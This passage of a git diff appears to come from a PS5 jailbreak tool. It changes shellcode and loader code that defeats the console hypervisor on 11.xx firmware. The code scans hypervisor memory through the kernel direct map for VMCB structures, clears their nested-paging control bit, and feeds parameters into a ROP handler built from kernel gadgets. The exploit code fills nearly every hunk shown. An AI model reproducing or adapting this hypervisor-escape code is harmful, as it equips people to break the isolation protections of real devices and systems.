@@ -215,6 +215,161 @@ index 31b8482..c0e251e 100644
  void notify_internal(uint8_t *msg);
  void enter_rest_mode(void);
  
+diff --git a/shellcode_break_hv/break_hv.c b/shellcode_break_hv/break_hv.c
+index 855a581..293b635 100644
+--- a/shellcode_break_hv/break_hv.c
++++ b/shellcode_break_hv/break_hv.c
+@@ -37,9 +37,10 @@ static __attribute__((noinline)) void vmcb_write32(uint64_t p, uint32_t v) {
+  * its ASID as the GameOS ASID, and write nothing unless the scan finds exactly
+  * one such VMCB and sixteen valid GameOS VMCBs. */
+ static void vmcb_disable_np_1160(uint64_t *param) {
+-  const uint64_t hv_offset = param[3];
+-  const uint64_t heap_lo = 0x62A00000ULL + hv_offset;
+-  const uint64_t heap_hi = 0x63800000ULL + hv_offset;
++  const uint64_t hv_region = param[3] ? param[3] : 0x62800000ULL;
++  const uint64_t pa_lo = param[8] ? param[8] : (hv_region + 0x200000ULL);
++  const uint64_t pa_hi = param[9] ? param[9] : (hv_region + 0x1000000ULL);
++  const uint64_t slot_mask = param[10] ? param[10] : 0x00FEULL;
+   const uint64_t dmap = param[1];
+   const uint64_t needle_rip = param[5];
+   const uint64_t needle_cr3 = param[6];
+@@ -54,17 +55,22 @@ static void vmcb_disable_np_1160(uint64_t *param) {
+   result[0] = MARK_ENTERED;
+   result[1] = MODE_STRIKE;
+ 
+-  for (uint64_t pa = heap_lo; pa < heap_hi; pa += 0x1000) {
+-    uint64_t p = dmap + pa;
+-    if (read64(p + VMCB_GUEST_CR3) == needle_cr3 &&
+-        read64(p + VMCB_GUEST_RIP) == needle_rip) {
+-      if (self_count++ == 0) {
+-        self_pa = pa;
+-        self_nctl = read64(p + VMCB_NESTED_CTRL);
+-        self_ncr3 = read64(p + VMCB_NESTED_CR3);
+-        self_asid = read32(p + VMCB_ASID);
+-        self_iopm = read64(p + VMCB_IOPM_BASE_PA);
+-        self_msrpm = read64(p + VMCB_MSRPM_BASE_PA);
++  for (uint64_t slot = 0; slot < 16; slot++) {
++    if (!(slot_mask & (1ULL << slot)))
++      continue;
++    uint64_t slot_base = hv_region + (slot << 21);
++    for (uint64_t pa = slot_base; pa < slot_base + 0x200000ULL; pa += 0x1000ULL) {
++      uint64_t p = dmap + pa;
++      if (read64(p + VMCB_GUEST_CR3) == needle_cr3 &&
++          read64(p + VMCB_GUEST_RIP) == needle_rip) {
++        if (self_count++ == 0) {
++          self_pa = pa;
++          self_nctl = read64(p + VMCB_NESTED_CTRL);
++          self_ncr3 = read64(p + VMCB_NESTED_CR3);
++          self_asid = read32(p + VMCB_ASID);
++          self_iopm = read64(p + VMCB_IOPM_BASE_PA);
++          self_msrpm = read64(p + VMCB_MSRPM_BASE_PA);
++        }
+       }
+     }
+   }
+@@ -72,24 +78,29 @@ static void vmcb_disable_np_1160(uint64_t *param) {
+   if (self_count != 1) {
+     error = 1;
+   } else if (self_nctl != 9 || self_asid == 0 || self_asid >= 16 ||
+-             (self_ncr3 & 0xfff) != 0 || self_ncr3 < heap_lo ||
+-             self_ncr3 >= heap_hi || (self_iopm & 0xfff) != 0 ||
+-             self_iopm < heap_lo || self_iopm >= heap_hi) {
++             (self_ncr3 & 0xfff) != 0 || self_ncr3 < pa_lo ||
++             self_ncr3 >= pa_hi || (self_iopm & 0xfff) != 0 ||
++             self_iopm < pa_lo || self_iopm >= pa_hi) {
+     error = 2;
+   }
+ 
+   if (error == 0) {
+-    for (uint64_t pa = heap_lo; pa < heap_hi; pa += 0x1000) {
+-      uint64_t p = dmap + pa;
+-      uint64_t ncr3 = read64(p + VMCB_NESTED_CR3);
+-      uint64_t iopm = read64(p + VMCB_IOPM_BASE_PA);
+-      if (read64(p + VMCB_NESTED_CTRL) == 9 &&
+-          read32(p + VMCB_ASID) == self_asid && (ncr3 & 0xfff) == 0 &&
+-          ncr3 >= heap_lo && ncr3 < heap_hi && (iopm & 0xfff) == 0 &&
+-          iopm >= heap_lo && iopm < heap_hi) {
+-        targets++;
+-        if (pa == self_pa)
+-          self_selected = 1;
++    for (uint64_t slot = 0; slot < 16; slot++) {
++      if (!(slot_mask & (1ULL << slot)))
++        continue;
++      uint64_t slot_base = hv_region + (slot << 21);
++      for (uint64_t pa = slot_base; pa < slot_base + 0x200000ULL; pa += 0x1000ULL) {
++        uint64_t p = dmap + pa;
++        uint64_t ncr3 = read64(p + VMCB_NESTED_CR3);
++        uint64_t iopm = read64(p + VMCB_IOPM_BASE_PA);
++        if (read64(p + VMCB_NESTED_CTRL) == 9 &&
++            read32(p + VMCB_ASID) == self_asid && (ncr3 & 0xfff) == 0 &&
++            ncr3 >= pa_lo && ncr3 < pa_hi && (iopm & 0xfff) == 0 &&
++            iopm >= pa_lo && iopm < pa_hi) {
++          targets++;
++          if (pa == self_pa)
++            self_selected = 1;
++        }
+       }
+     }
+     if (targets != 16)
+@@ -101,28 +112,38 @@ static void vmcb_disable_np_1160(uint64_t *param) {
+   /* No hypervisor write is reachable until all cardinality and identity
+    * checks above pass. */
+   if (error == 0) {
+-    for (uint64_t pa = heap_lo; pa < heap_hi; pa += 0x1000) {
+-      uint64_t p = dmap + pa;
+-      uint64_t nctl = read64(p + VMCB_NESTED_CTRL);
+-      uint64_t ncr3 = read64(p + VMCB_NESTED_CR3);
+-      uint64_t iopm = read64(p + VMCB_IOPM_BASE_PA);
+-      if (nctl == 9 && read32(p + VMCB_ASID) == self_asid &&
+-          (ncr3 & 0xfff) == 0 && ncr3 >= heap_lo && ncr3 < heap_hi &&
+-          (iopm & 0xfff) == 0 && iopm >= heap_lo && iopm < heap_hi) {
+-        vmcb_write64(p + VMCB_NESTED_CTRL, nctl & ~1ULL);
+-        vmcb_write32(p + VMCB_CLEAN, 0);
+-        written++;
++    for (uint64_t slot = 0; slot < 16; slot++) {
++      if (!(slot_mask & (1ULL << slot)))
++        continue;
++      uint64_t slot_base = hv_region + (slot << 21);
++      for (uint64_t pa = slot_base; pa < slot_base + 0x200000ULL; pa += 0x1000ULL) {
++        uint64_t p = dmap + pa;
++        uint64_t nctl = read64(p + VMCB_NESTED_CTRL);
++        uint64_t ncr3 = read64(p + VMCB_NESTED_CR3);
++        uint64_t iopm = read64(p + VMCB_IOPM_BASE_PA);
++        if (nctl == 9 && read32(p + VMCB_ASID) == self_asid &&
++            (ncr3 & 0xfff) == 0 && ncr3 >= pa_lo && ncr3 < pa_hi &&
++            (iopm & 0xfff) == 0 && iopm >= pa_lo && iopm < pa_hi) {
++          vmcb_write64(p + VMCB_NESTED_CTRL, nctl & ~1ULL);
++          vmcb_write32(p + VMCB_CLEAN, 0);
++          written++;
++        }
+       }
+     }
+-    for (uint64_t pa = heap_lo; pa < heap_hi; pa += 0x1000) {
+-      uint64_t p = dmap + pa;
+-      uint64_t ncr3 = read64(p + VMCB_NESTED_CR3);
+-      uint64_t iopm = read64(p + VMCB_IOPM_BASE_PA);
+-      if (read64(p + VMCB_NESTED_CTRL) == 8 &&
+-          read32(p + VMCB_ASID) == self_asid && (ncr3 & 0xfff) == 0 &&
+-          ncr3 >= heap_lo && ncr3 < heap_hi && (iopm & 0xfff) == 0 &&
+-          iopm >= heap_lo && iopm < heap_hi && read32(p + VMCB_CLEAN) == 0)
+-        verified++;
++    for (uint64_t slot = 0; slot < 16; slot++) {
++      if (!(slot_mask & (1ULL << slot)))
++        continue;
++      uint64_t slot_base = hv_region + (slot << 21);
++      for (uint64_t pa = slot_base; pa < slot_base + 0x200000ULL; pa += 0x1000ULL) {
++        uint64_t p = dmap + pa;
++        uint64_t ncr3 = read64(p + VMCB_NESTED_CR3);
++        uint64_t iopm = read64(p + VMCB_IOPM_BASE_PA);
++        if (read64(p + VMCB_NESTED_CTRL) == 8 &&
++            read32(p + VMCB_ASID) == self_asid && (ncr3 & 0xfff) == 0 &&
++            ncr3 >= pa_lo && ncr3 < pa_hi && (iopm & 0xfff) == 0 &&
++            iopm >= pa_lo && iopm < pa_hi && read32(p + VMCB_CLEAN) == 0)
++          verified++;
++      }
+     }
+     if (written != 16 || verified != 16)
+       error = 5;
 diff --git a/shellcode_hv/boot_linux.c b/shellcode_hv/boot_linux.c
 index 0f46d58..681cfc1 100644
 --- a/shellcode_hv/boot_linux.c
@@ -664,10 +819,107 @@ index e4a38d6..7eb61d4 100644
    char boot_dir[512];
    char fw_path[512];
 diff --git a/source/hv_defeat_1160.c b/source/hv_defeat_1160.c
-index f158a51..2b26c01 100644
+index f158a51..bfd24e0 100644
 --- a/source/hv_defeat_1160.c
 +++ b/source/hv_defeat_1160.c
-@@ -648,6 +648,6 @@ int hv_defeat_1160(void *shellcode_kernel, size_t shellcode_kernel_len) {
+@@ -319,6 +319,49 @@ static int build_arm(uint8_t *arm, uint64_t arm_va, uint64_t hook_target,
+   return off <= 0x400 ? 0 : -1;
+ }
+ 
++static int dmap_slot_2m_mapped(uint64_t pa) {
++  uint64_t va = dmap + pa;
++  uint64_t table = cr3;
++
++  for (int level = 0; level < 2; level++) {
++    int shift = 39 - level * 9;
++    uint64_t index = (va >> shift) & 0x1ff;
++    uint64_t entry = kread64(dmap + PAGE_PA(table) + index * 8);
++    if (!PAGE_P(entry))
++      return 0;
++    if (level == 1 && PAGE_PS(entry))
++      return ((PAGE_PA(entry) & ~0x3fffffffULL) + (pa & 0x3fffffffULL)) == pa;
++    table = PAGE_PA(entry);
++  }
++
++  uint64_t pde = kread64(dmap + table + pmap_pde_index(va) * 8);
++  if (!PAGE_P(pde))
++    return 0;
++  if (PAGE_PS(pde))
++    return PAGE_PA(pde) == pa;
++
++  uint64_t pt_base = PAGE_PA(pde);
++  for (uint64_t i = 0; i < 512; i++) {
++    uint64_t pte = kread64(dmap + pt_base + i * 8);
++    if (!PAGE_P(pte) || PAGE_PA(pte) != pa + (i << 12))
++      return 0;
++  }
++  return 1;
++}
++
++static uint64_t compute_pro_1160_slot_mask(uint64_t region) {
++  uint64_t mask = 0;
++  const uint64_t skip_slot = HV_CODE_OFFSET_PRO >> 21;
++
++  for (uint64_t slot = 1; slot < 16; slot++) {
++    if (slot == skip_slot)
++      continue;
++    if (dmap_slot_2m_mapped(region + (slot << 21)))
++      mask |= (1ULL << slot);
++  }
++  return mask;
++}
++
+ static int build_handler(uint8_t *handler, uint64_t handler_va,
+                          uint64_t resume_cave, uint64_t db_gate,
+                          uint64_t saved_gate_lo, uint64_t kernel_cr3) {
+@@ -327,13 +370,27 @@ static int build_handler(uint8_t *handler, uint64_t handler_va,
+   uint64_t oracle = resume_cave + CAVE_ORACLE_OFF;
+   size_t save_addr_off, restore_rdi_off;
+   size_t off = STACK_TOP_OFF;
+-  uint64_t hv_offset = 0;
++  uint64_t hv_region_param = HV_BASE_REGULAR;
++  uint64_t pa_lo = HV_BASE_REGULAR + 0x200000ULL;
++  uint64_t pa_hi = HV_BASE_REGULAR + 0x1000000ULL;
++  uint64_t slot_mask = 0x00FEULL;
+ 
+   if (linux_i.kit_type == KIT_RETAIL_PRO) {
+     uint64_t hv_region = derive_h();
+-    if (!hv_region)
++    if (!hv_region || (hv_region & 0x1fffffULL) != 0)
++      return -1;
++    hv_region_param = hv_region;
++    pa_lo = hv_region;
++    pa_hi = hv_region + 0x2000000ULL;
++    slot_mask = compute_pro_1160_slot_mask(hv_region);
++    psw_log("PS5 Pro 11.xx HV scan: region=0x%llx pa=[0x%llx..0x%llx) slot_mask=0x%04llx\n",
++            (unsigned long long)hv_region_param, (unsigned long long)pa_lo,
++            (unsigned long long)pa_hi, (unsigned long long)slot_mask);
++    rescue_log("PS5 Pro 11.xx HV scan: region=0x%llx pa=[0x%llx..0x%llx) slot_mask=0x%04llx",
++               (unsigned long long)hv_region_param, (unsigned long long)pa_lo,
++               (unsigned long long)pa_hi, (unsigned long long)slot_mask);
++    if (!slot_mask)
+       return -1;
+-    hv_offset = hv_region + HV_CODE_OFFSET_PRO - HV_BASE_REGULAR;
+   }
+ 
+   memset(handler, 0, 0x400);
+@@ -371,11 +428,14 @@ static int build_handler(uint8_t *handler, uint64_t handler_va,
+   STORE_PARAM(0xf00, kg(env_offset.MP_STARTUP_INIT_VECTOR));
+   STORE_PARAM(0xf08, dmap);
+   STORE_PARAM(0xf10, oracle);
+-  STORE_PARAM(0xf18, hv_offset);
++  STORE_PARAM(0xf18, hv_region_param);
+   STORE_PARAM(0xf20, resume_cave + CAVE_STASH_OFF);
+   STORE_PARAM(0xf28, payload_va);
+   STORE_PARAM(0xf30, kernel_cr3);
+   STORE_PARAM(0xf38, AP_MODE_1160);
++  STORE_PARAM(0xf40, pa_lo);
++  STORE_PARAM(0xf48, pa_hi);
++  STORE_PARAM(0xf50, slot_mask);
+ #undef STORE_PARAM
+ 
+   if (chain_q(handler, &off, 0x400, kg(env_offset.GAD_POP_RDI_RET)))
+@@ -648,6 +708,6 @@ int hv_defeat_1160(void *shellcode_kernel, size_t shellcode_kernel_len) {
     * the #GP/#SX copy-and-transfer chain after NPT has been disabled. */
    kwrite64(kg(env_offset.ACPIGBL_FACS), kg(env_offset.ACPIGBL_FACS) - 8);
  
@@ -1198,7 +1450,7 @@ index 66d5d88..15e3e43 100644
             overwritten, first_overwritten,
             (unsigned long long)pages[first_overwritten].source_pa);
 diff --git a/source/main.c b/source/main.c
-index b6e1372..16c7c36 100644
+index b6e1372..17770f4 100644
 --- a/source/main.c
 +++ b/source/main.c
 @@ -1,7 +1,20 @@
@@ -1222,7 +1474,7 @@ index b6e1372..16c7c36 100644
  #include "config.h"
  #include "hv_defeat_13xx.h"
  #include "loader.h"
-@@ -13,57 +26,240 @@
+@@ -13,57 +26,259 @@
  // files are staged, so it must not exit after that.
  static int fail_after_staging(void) {
    if (PS5_FW_IS_11XX(fw)) {
@@ -1303,6 +1555,25 @@ index b6e1372..16c7c36 100644
 +  if (b[0] == 0x31544f4f42575350ULL) kwrite64(dmap + 0x111000000ULL, 0);
 +  if (g[0] == 0x31474f5250575350ULL) kwrite64(dmap + 0x111000400ULL, 0);
 +  if (v[0] == 0x314d415256575350ULL) kwrite64(dmap + 0x111000800ULL, 0);
++  if (PS5_FW_IS_11XX(fw) && env_offset.DATA_CAVE != 0) {
++    uint64_t rcave = ktext + env_offset.DATA_CAVE;
++    uint64_t save_st = kread64(rcave + 0x3000ULL);
++    uint64_t orc[8] = {0}, ext[10] = {0};
++    kread(rcave + 0x440ULL, orc, sizeof(orc));
++    kread(rcave + 0x3400ULL, ext, sizeof(ext));
++    if (save_st != 0 || orc[0] != 0 || orc[4] != 0) {
++      psw_log("previous 11.xx wake state: save=0x%llx mark0=0x%llx mark3=0x%llx chain=0x%llx err=%llu self_cnt=%llu targets=%llu written=%llu verified=%llu self_pa=0x%llx\n",
++              (unsigned long long)save_st, (unsigned long long)orc[0], (unsigned long long)orc[3],
++              (unsigned long long)orc[4], (unsigned long long)ext[0], (unsigned long long)ext[2],
++              (unsigned long long)ext[3], (unsigned long long)ext[8], (unsigned long long)ext[9],
++              (unsigned long long)ext[1]);
++      rescue_log("Previous 11.xx wake state: save=0x%llx mark0=0x%llx mark3=0x%llx chain=0x%llx err=%llu self_cnt=%llu targets=%llu written=%llu verified=%llu self_pa=0x%llx",
++                 (unsigned long long)save_st, (unsigned long long)orc[0], (unsigned long long)orc[3],
++                 (unsigned long long)orc[4], (unsigned long long)ext[0], (unsigned long long)ext[2],
++                 (unsigned long long)ext[3], (unsigned long long)ext[8], (unsigned long long)ext[9],
++                 (unsigned long long)ext[1]);
++    }
++  }
 +}
 +
 +/* v1.3.3: kstuff and etaHEN hook the kernel. After the hypervisor step the next process start ends in a kernel panic
@@ -1471,7 +1742,7 @@ index b6e1372..16c7c36 100644
    enter_rest_mode();
  
    while (1) {
-@@ -73,6 +269,7 @@ int main(void) {
+@@ -73,6 +288,7 @@ int main(void) {
    return 0;
  
  err:
